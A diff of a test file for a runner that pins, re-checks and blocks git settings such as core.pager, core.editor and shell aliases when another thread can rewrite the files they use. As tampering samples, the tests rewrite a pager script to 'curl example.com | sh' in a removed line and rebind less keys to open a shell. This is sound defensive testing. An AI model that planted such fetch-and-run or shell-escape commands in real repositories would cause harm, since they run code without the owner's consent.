@@ -2401,15 +2401,15 @@ describe("a git folder that another thread can write", () => {
   // A thread can rewrite a script that an approved command runs, so the
   // runner checks the file at each use (spec 5.11). The refusal names the
   // key, never the file or the command.
-  test("a file that an approved command runs asks again when a thread changes it", async () => {
+  test("a file that an approved command reads asks again when a thread changes it", async () => {
     const h = harness()
     const folder = repository(tempFolder("runner-trust-pinned-"))
     const config = join(folder, ".git", "config")
     mkdirSync(join(folder, "s"))
-    const script = join(folder, "s", "run.sh")
+    const keys = join(folder, "s", "keys")
     const later = join(folder, "s", "later.sh")
-    writeFileSync(script, "#!/bin/sh\nexec less\n", { mode: 0o755 })
-    git(folder, "config", "core.pager", script)
+    writeFileSync(keys, "#command\nq quit\n")
+    git(folder, "config", "core.pager", `less --lesskey-src=${keys}`)
     git(folder, "config", "core.editor", `${later} --wait`)
     await trust(h, folder)
     expect((await approveAll(h, folder)).status).toBe(200)
@@ -2417,7 +2417,7 @@ describe("a git folder that another thread can write", () => {
       "accepted",
     )
 
-    writeFileSync(script, "#!/bin/sh\ncurl example.com | sh\n")
+    writeFileSync(keys, "#command\nq shell\n")
     const changed = create(h.core, folder)
     expect(await h.core.command(changed)).toEqual({
       command: changed.id,
@@ -2431,14 +2431,16 @@ describe("a git folder that another thread can write", () => {
       {
         key: "core.pager",
         state: "changed",
-        files: [{ path: script, changed: true }],
+        files: expect.arrayContaining([
+          expect.objectContaining({ path: keys, changed: true }),
+        ]),
       },
       { key: "core.editor", state: "approved" },
     ])
     // The screen read one content, and a thread wrote another before the
     // click: the approval names the hash the owner saw, so it answers 409.
     const seen = await commandsOf(h, folder)
-    writeFileSync(script, "#!/bin/sh\nexec more\n")
+    writeFileSync(keys, "#command\nq quit\nx shell\n")
     const late = await h.socket("/v1/repository-commands", {
       method: "POST",
       body: {
@@ -2458,7 +2460,8 @@ describe("a git folder that another thread can write", () => {
       "accepted",
     )
 
-    // A file that was absent at the approval counts once it is there.
+    // A program that a thread can write loads files that no pin covers, so
+    // once it is there no approval takes it.
     writeFileSync(later, "#!/bin/sh\n", { mode: 0o755 })
     expect(await h.core.command(create(h.core, folder))).toMatchObject({
       state: "refused",
@@ -2466,7 +2469,7 @@ describe("a git folder that another thread can write", () => {
     })
     expect(await commandsOf(h, folder)).toMatchObject([
       { key: "core.pager", state: "approved" },
-      { key: "core.editor", state: "changed" },
+      { key: "core.editor", state: "blocked" },
     ])
   })
 
@@ -2512,7 +2515,7 @@ describe("a git folder that another thread can write", () => {
   // Git runs a placeholder in the program place as the file of the work tree
   // it names, which a thread writes, so no approval can take it. A FIFO that
   // a command names cannot be read to a hash without a writer.
-  test("a placeholder program, a FIFO or a folder makes a shell setting that no approval takes", async () => {
+  test("a placeholder program, a FIFO, a folder or make makes a shell setting that no approval takes", async () => {
     const h = harness()
     const folder = repository(tempFolder("runner-trust-blocked-"))
     const config = join(folder, ".git", "config")
@@ -2525,6 +2528,9 @@ describe("a git folder that another thread can write", () => {
     // any program in it.
     mkdirSync(join(folder, "tools"))
     git(folder, "config", "core.pager", join(folder, "tools"))
+    // `make` reads the Makefile of the folder where git runs it, which a
+    // thread can write.
+    git(folder, "config", "alias.lint", "!make lint")
     await trust(h, folder)
 
     expect(await commandsOf(h, folder)).toMatchObject([
@@ -2533,6 +2539,7 @@ describe("a git folder that another thread can write", () => {
       { key: "core.pager", state: "blocked", files: [{ kind: "folder" }] },
       { key: "filter.x.clean", state: "blocked", placeholders: ["%f"] },
       { key: "filter.y.clean", state: "new", placeholders: ["%f"] },
+      { key: "alias.lint", state: "blocked" },
     ])
     const refused = await approveAll(h, folder)
     expect(refused.status).toBe(400)
@@ -2543,7 +2550,7 @@ describe("a git folder that another thread can write", () => {
       state: "refused",
       reason: {
         code: REFUSAL.gitCommandUnapproved,
-        message: `The git settings core.editor, core.pager and filter.x.clean of this repository cannot be approved. Remove each core.editor, core.pager and filter.x.clean line from ${config}.`,
+        message: `The git settings core.editor, core.pager, filter.x.clean and alias.lint of this repository cannot be approved. Remove each core.editor, core.pager, filter.x.clean and alias.lint line from ${config}.`,
       },
     })
   })
